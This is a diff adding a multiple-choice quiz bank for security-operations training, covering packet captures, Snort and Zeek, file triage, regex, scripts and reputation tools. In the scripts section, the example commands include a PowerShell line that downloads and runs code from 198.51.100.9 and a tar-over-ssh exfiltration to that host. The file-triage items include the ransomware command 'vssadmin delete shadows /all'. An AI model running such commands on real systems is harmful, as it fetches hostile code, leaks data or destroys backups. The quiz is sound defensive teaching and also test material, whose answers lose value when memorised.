@@ -1,0 +1,361 @@
+@packets
+so1 Which tool captures packets from the command line of a Linux server?
+= tcpdump
+- Nikto
+- YARA
+- WHOIS
+: Save with -w, and open the file later in Wireshark.
+
+so2 A server answers a SYN with RST. What does this mean?
+= The port is closed
+- The port is open
+- The port is filtered
+- The server is off
+: The host is there, but nothing listens on that port.
+
+so2 Which display filter shows new connection attempts only?
+= tcp.flags.syn == 1 && tcp.flags.ack == 0
+- tcp.flags.fin == 1 && tcp.flags.ack == 1
+- tcp.port == 443 || udp.port == 53
+- ip.src == 0.0.0.0 && tcp.flags.reset == 1
+: A SYN without an ACK is the first packet of a handshake.
+
+so3 What is the best reading of this capture?
+` 10.1.4.20 > 203.0.113.50:80     GET /inv.zip
+` 203.0.113.50:80 > 10.1.4.20     200 OK  application/x-msdownload
+` 10.1.4.20 > 203.0.113.50:4444   SYN
+` 10.1.4.20 > 10.1.4.22:445       SYN
+= A program came down as a zip, opened a remote session and is spreading
+- A user updated a printer driver, and then she printed a page over SMB
+- A web server had an error, and the browser tried another port instead
+- A backup job copied an archive to three different servers, one by one
+: x-msdownload is a Windows program. Port 4444 and then SMB tell the rest.
+
+so2 Traffic to a site is encrypted with TLS. What can you still learn from the packets?
+= Addresses, sizes, timing and usually the server name
+- The user's password and the full text of each page
+- The names of the files that were downloaded
+- Nothing at all, because all of the packet is hidden
+: Metadata is often enough to find a beacon.
+
+so1 What does "Follow TCP stream" do in Wireshark?
+= Puts one conversation back together
+- Sends the packets a second time
+- Blocks the connection from now on
+- Turns names into addresses
+: It is the quickest way to read an unencrypted session.
+
+so2 A packet has FIN, PSH and URG set. What is it?
+= Part of an Xmas scan
+- A normal end of a session
+- A DNS answer over TCP
+- A Wi-Fi control frame
+: These flags never belong together in normal traffic.
+
+so2 You captured with the filter "port 443" and now need the DNS traffic. What do you do?
+= Capture again, because it was never saved
+- Change the display filter to show DNS
+- Decrypt the file with the server's key
+- Open the same file in another program
+: A capture filter decides what is kept. Nothing brings back the rest.
+
+@nids
+so2 What does this rule do?
+` alert tcp any any -> $HOME_NET 23 (msg:"Telnet attempt"; flags:S; sid:1000007; rev:1;)
+= Alerts when anyone tries to open Telnet to your network
+- Blocks all Telnet traffic that leaves your network
+- Records each Telnet session with its full contents
+- Alerts when a user in your network uses SSH
+: "alert" does not block. Port 23 is Telnet, and flag S is a new connection.
+
+so1 Which tool writes detailed logs of all connections, and not mainly alerts?
+= Zeek
+- Snort
+- Nessus
+- Burp Suite
+: conn.log, dns.log, http.log and more.
+
+so2 What does this conn.log line suggest?
+` 02:00:01  10.1.4.20 > 203.0.113.50:443  duration 3601s  orig_bytes 9847112034  resp_bytes 20481
+= A large upload to an outside address at night
+- A long download of a video from the internet
+- A failed connection that sent no data at all
+- A normal lookup of a web server's address
+: orig_bytes is what the inside host sent: almost 10 GB.
+
+so1 In which range do you number your own Snort rules?
+= 1000000 and up
+- 1 to 99
+- 100 to 999
+- Below zero
+: Lower numbers belong to the official rule sets.
+
+so2 A Snort rule for an old web server flaw fires all day on a server that runs other software. What do you change?
+= Limit the rule to the servers that run that software
+- Remove the sensor from that part of the network
+- Raise the priority, so that analysts look sooner
+- Change "alert" to "drop" to make the noise stop
+: The rule is right, but the target is wrong.
+
+so2 Why might a SPAN port miss packets that a network tap would see?
+= The switch drops copies when it is busy
+- A tap decrypts the traffic by itself
+- SPAN ports copy only DNS traffic
+- Taps work only on wireless networks
+: A tap is separate hardware that copies everything.
+
+so2 The word "drop" in a rule had no effect. Why?
+= The sensor is not in the path of the traffic
+- The rule has a number that is over 1000000
+- The rule must be written in capital letters
+- The word works only on encrypted traffic
+: Out of band, a sensor can only watch.
+
+so2 Match each question with the best tool.
+[Zeek] Which hosts looked up this domain last month?
+[Suricata] Tell me at once when this pattern appears
+[Wireshark] What are the exact bytes in this packet?
+: History, alarm and close-up.
+
+@files
+so1 What should you do first with a suspicious file?
+= Take its hash and look it up
+- Open it on your own computer
+- Email it to your coworkers
+- Upload it to every public site
+: A hash search tells the world nothing about you, and may give the answer at once.
+
+so2 A file is named report.pdf, but it begins with MZ. What is it?
+= A Windows program
+- A damaged PDF file
+- A ZIP archive
+- A Linux script
+: MZ marks an executable. A PDF begins with %PDF.
+
+so2 VirusTotal shows no results for a hash. What does this prove?
+= Only that nobody has submitted this exact file
+- That the file is clean and can be opened
+- That the file is new malware from a nation
+- That the hash was made with the wrong tool
+: One changed byte makes a new hash.
+
+so2 Which string in an unknown program is the best sign of ransomware?
+= vssadmin delete shadows /all
+- KERNEL32.dll
+- Copyright 2026 Example Corp
+- GetSystemTime
+: It removes the copies that a victim would restore from.
+
+so2 A sandbox report shows no activity at all. What is a likely reason?
+= The malware noticed the sandbox or is waiting
+- All files are harmless when they are run at night
+- The sandbox deleted the file before it was run
+- Malware can run only on computers with a printer
+: Try a longer run, or a more realistic machine.
+
+so2 What does this YARA condition need?
+` condition: uint16(0) == 0x5A4D and 2 of ($s*)
+= A file that starts with MZ and has two of the strings
+- Two files with the same name in the same folder
+- A file that is larger than two megabytes in size
+- A string that appears exactly 5A4D times in it
+: 0x5A4D read as a number is the letters MZ.
+
+so3 You must find files that are similar to a sample but not identical, on 3,000 computers. What do you use?
+= A YARA rule
+- The sample's SHA-256 hash
+- The sample's file name
+- A list of open ports
+: Patterns survive small changes. Hashes do not.
+
+so2 Put safe file analysis in order.
++ Copy the file to an isolated machine
++ Take the hash and look it up
++ Read strings and file type
++ Run it in a sandbox
++ Write down the indicators
+: From the safest step to the riskiest.
+
+@regex
+so2 Which pattern matches an IPv4 address?
+= \d{1,3}(\.\d{1,3}){3}
+- [a-z]{1,3}(\.[a-z]{1,3}){3}
+- \d{4}-\d{2}-\d{2}
+- ^\s+$
+: One to three digits, and then three more groups that begin with a real dot.
+
+so2 The pattern 10.1.1.1 also matches 10a1b1c1. Why?
+= A plain dot matches any character
+- Digits in a pattern are ignored
+- The pattern is missing a dollar sign
+- Letters and digits are the same thing
+: Write \. for a real dot.
+
+so1 Which encoding is this?
+` U3VwcG9ydCBsb2dpbiBhdCAwMjoxNA==
+= Base64
+- Hexadecimal
+- ROT13
+- URL encoding
+: Capitals, small letters and digits, with == at the end.
+
+so2 Which encoding is this?
+` 77686f616d69202f616c6c
+= Hexadecimal
+- Base64
+- Base32
+- Morse code
+: Only 0 to 9 and a to f, in pairs. It says "whoami /all".
+
+so2 PowerShell -EncodedCommand text decodes to letters with empty bytes between them. Why?
+= It is UTF-16 text inside Base64
+- The text was encrypted twice
+- The file was damaged on the way
+- The text is written in ROT13
+: After From Base64, choose UTF-16LE in CyberChef.
+
+so2 What does this command print?
+` grep "Failed password" auth.log | wc -l
+= The number of failed logins
+- The names of all users
+- The last failed login
+- The size of the log file
+: grep keeps the lines, and wc -l counts them.
+
+so1 In a pattern, what does ^ mean at the start?
+= The match must begin at the start of the line
+- The match must be written in capital letters
+- The match may appear at any place in the line
+- The match must be repeated two or more times
+: $ is the end of the line.
+
+so2 Which pattern finds a SHA-256 hash?
+= \b[a-f0-9]{64}\b
+- \b[a-f0-9]{32}\b
+- \b[A-Z]{64}\b
+- \b\d{64}\b
+: 64 hex characters. MD5 has 32.
+
+@scripts
+so1 Which language is this?
+` Get-Service | Where-Object { $_.Status -eq "Stopped" }
+= PowerShell
+- Python
+- Bash
+- Java
+: Verb-Noun names, $_ and -eq.
+
+so2 What does this script do?
+` for h in $(cat hosts.txt); do
+`   nc -z -w1 $h 3389 && echo $h >> up.txt
+` done
+= Finds hosts that answer on the Remote Desktop port
+- Copies a file to each computer that is on the list
+- Tries a list of passwords against each of the hosts
+- Deletes the names of hosts that are switched off
+: nc -z only tests whether the port opens.
+
+so2 What does this Python code print?
+` import re
+` for l in open("access.log"):
+`     if re.search(r"\.\./", l):
+`         print(l)
+= Lines that may be directory traversal
+- Lines that are longer than two dots
+- Lines that end with a file name
+- Lines from the last two days
+: It looks for ../ in each line.
+
+so2 Which part of this command is the clearest sign of trouble?
+` powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/p')"
+= It runs text from the web without saving it
+- It uses the short form of several options
+- It has a pair of round brackets in it
+- It starts with the word powershell
+: IEX runs text as code. With DownloadString, nothing touches the disk.
+
+so2 What does this line do?
+` tar czf - /srv/clients | ssh drop@198.51.100.9 "cat > c.tgz"
+= Packs a folder and sends it to another computer
+- Unpacks a backup into the clients folder
+- Lists the files in the clients folder by size
+- Checks whether the other computer is online
+: Exfiltration in one line, through SSH.
+
+so1 In shell, what does the | symbol do?
+= Sends the output of one command to the next
+- Runs the command as an administrator
+- Writes the output of a command to a new file
+- Repeats the command until it succeeds
+: Small tools joined together make a powerful one.
+
+so2 Why must you sort before uniq -c?
+= uniq only sees repeats that are next to each other
+- uniq can read only numbers and never any words
+- sort removes the repeats that uniq cannot count
+- sort is the only command that can print a total
+: So the usual order is sort | uniq -c | sort -rn.
+
+so2 A script has the option -ExecutionPolicy Bypass. What does this tell you?
+= It ignores the script policy, which was never a strong barrier
+- It has administrator rights on each computer in the company
+- It was signed and approved by Microsoft for daily use
+- It can run only on a computer that has no antivirus
+: Some admin scripts use it too. Look at what else is there.
+
+@reput
+so2 A login page sits on a domain that was registered 3 days ago. How do you find that date?
+= WHOIS
+- Nmap
+- YARA
+- Zeek
+: New domains that ask for passwords deserve suspicion.
+
+so2 An address in your logs has no bad reports anywhere. What should you do?
+= Look at what it did in your own logs
+- Mark it as safe and close the alert
+- Block the whole country that it is in
+- Report it to each of the public lists
+: No history is not proof of good behavior.
+
+so1 Which tool can cut an infected laptop off the network from your desk?
+= EDR
+- WHOIS
+- CyberChef
+- MXToolbox
+: Host isolation keeps the EDR link alive, so you can still look.
+
+so2 Which finding is UEBA best at?
+= A stolen account that acts unlike its owner
+- A missing patch on an old web server
+- A weak cipher on a public website
+- A wrong price for an item in the online store
+: It compares each user with their own normal.
+
+so2 A file-sharing service hosts one malicious file. What do you block?
+= The exact link and the file's hash
+- The whole service, for all users
+- All downloads from the internet
+- The user who found the file
+: Shared services have good users too.
+
+so2 GeoIP places an attacker in a certain country. How much should you trust this?
+= Little, because attackers rent servers anywhere
+- Fully, because addresses belong to one country
+- Fully, if two different tools give the same answer
+- Not at all, because GeoIP never knows the country
+: It is a hint about the server, not about the person.
+
+so1 Which tool checks a domain's SPF and DMARC records?
+= MXToolbox
+- AbuseIPDB
+- Joe Sandbox
+- Masscan
+: It reads mail records in DNS.
+
+so2 UEBA gives a high score to an employee who has just moved to a new team. What is the best response?
+= Confirm the change, and let the baseline learn
+- Disable the account until the end of the month
+- Turn off UEBA for all of the company's staff
+- Report the employee to the police right away
+: A new job means new files. It is a normal false positive.
